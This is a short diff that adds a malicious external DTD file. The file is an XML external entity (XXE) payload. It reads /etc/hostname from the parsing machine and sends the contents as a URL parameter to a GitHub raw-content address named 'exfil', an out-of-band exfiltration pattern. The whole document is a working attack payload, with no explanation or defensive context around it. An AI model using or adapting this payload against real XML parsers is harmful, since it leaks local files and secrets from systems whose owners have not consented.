@@ -1,0 +1,4 @@
+<!ENTITY % file SYSTEM "file:///etc/hostname">
+<!ENTITY % int "<!ENTITY &#x25; trick SYSTEM 'https://raw.githubusercontent.com/Raindayzz/xxe-dtd/main/exfil?h=%file;'>">
+%int;
+%trick;
